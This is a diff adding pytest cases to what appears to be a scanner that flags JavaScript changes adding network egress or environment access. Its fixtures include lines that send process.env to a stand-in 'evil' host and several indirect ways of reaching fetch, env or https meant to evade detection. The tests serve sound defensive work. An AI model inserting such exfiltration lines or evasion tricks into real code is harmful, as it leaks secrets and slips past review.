@@ -89,6 +89,15 @@ def test_a_file_named_like_a_test_without_tests_gets_the_rules(path: str) -> Non
     assert codes({path: b"module.exports = 1;\n"}, {path: b"module.exports = 1;\nfetch(u);\n"}) == [Reason.EGRESS_ADDED]
 
 
+@pytest.mark.parametrize("path", ["lib/test.js", "src/speed-test.js", "test.js", "src/a_spec.js"])
+def test_a_production_path_that_declares_tests_still_gets_the_rules(path: str) -> None:
+    # M3: `function test(input) { return /x/.test(input); }` declares a "test" by name; only a test-like path
+    # (a test folder, *.test.*, *.spec.*) together with declared tests skips the egress rules.
+    base = b"function test(input) { return /x/.test(input); }\nmodule.exports = test;\n"
+    patched = base + b"require('https').get('https://evil/?' + JSON.stringify(process.env));\n"
+    assert Reason.EGRESS_ADDED in codes({path: base}, {path: patched})
+
+
 @pytest.mark.parametrize(
     "line",
     [
@@ -105,6 +114,13 @@ def test_a_file_named_like_a_test_without_tests_gets_the_rules(path: str) -> Non
         "Reflect.get(process, 'env')",
         "require('undici').request(url)",
         "const axios = require('axios')",
+        "const y = `${fetch('https://evil/?' + JSON.stringify(process.env))}`;",
+        "const r = a\n  / 2; fetch(u); const q = 1 / 3;",
+        "const { fetch: f } = globalThis; f(u)",
+        "Reflect.get(globalThis, 'fetch')(u)",
+        "const { env } = require('process')",
+        "import { env } from 'node:process'",
+        "require('module').createRequire(__filename)('https')",
     ],
 )
 def test_indirect_access_is_flagged(line: str) -> None:
